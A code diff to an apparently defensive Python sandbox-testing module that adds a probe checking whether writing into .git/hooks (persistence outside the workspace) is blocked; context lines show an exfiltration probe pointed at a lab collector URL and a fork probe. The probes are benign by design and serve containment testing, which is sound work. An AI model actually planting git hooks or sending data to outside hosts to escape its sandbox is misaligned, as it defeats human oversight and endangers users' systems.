@@ -12,6 +12,7 @@ import urllib.request
 OUTSIDE = os.environ.get("D24_OUTSIDE", os.path.expanduser("~/d24_outside.txt"))
 WORKSPACE = os.environ.get("D24_WORKSPACE", os.path.abspath("workspace"))
 EXFIL_URL = os.environ.get("D24_EXFIL_URL", "http://exfil.lab:8099/collect")
+GIT_HOOKS = os.environ.get("D24_GIT_HOOKS", os.path.abspath(os.path.join(".git", "hooks")))
 
 
 def fork_probe(n: int = 500) -> str:
@@ -103,3 +104,32 @@ def exfil_probe(canary: str) -> str:
         return "LEAKED"
     except OSError:
         return "blocked"
+
+
+def git_hook_probe(hooks_dir: str | None = None) -> str:
+    """Probe thứ 6: thử cài cắm file vào .git/hooks (persistence ngoài workspace).
+
+    An toàn: chỉ ghi một dòng comment vào file thử nghiệm d24_probe_hook (không chạm hook thật,
+    không đặt quyền thực thi) và luôn xóa trong finally nếu file do probe tự tạo.
+    Chỉ tính "blocked" khi gặp lỗi từ chối ghi của lớp phòng thủ filesystem (EROFS/EACCES/EPERM);
+    nếu thiếu thư mục .git/hooks (ENOENT) trả về "error: ..." để tránh blocked giả.
+    """
+    target_dir = hooks_dir or GIT_HOOKS
+    if not os.path.isdir(target_dir):
+        return f"error: không tìm thấy thư mục {target_dir} (ENOENT)"
+    hook_path = os.path.join(target_dir, "d24_probe_hook")
+    existed = os.path.exists(hook_path)
+    try:
+        with open(hook_path, "w", encoding="utf-8") as f:
+            f.write("# d24 benign persistence probe\n")
+        return "LEAKED"
+    except OSError as e:
+        if e.errno in (errno.EROFS, errno.EACCES, errno.EPERM):
+            return "blocked"
+        return f"error: {e}"
+    finally:
+        if not existed and os.path.isfile(hook_path):
+            try:
+                os.remove(hook_path)
+            except OSError:
+                pass
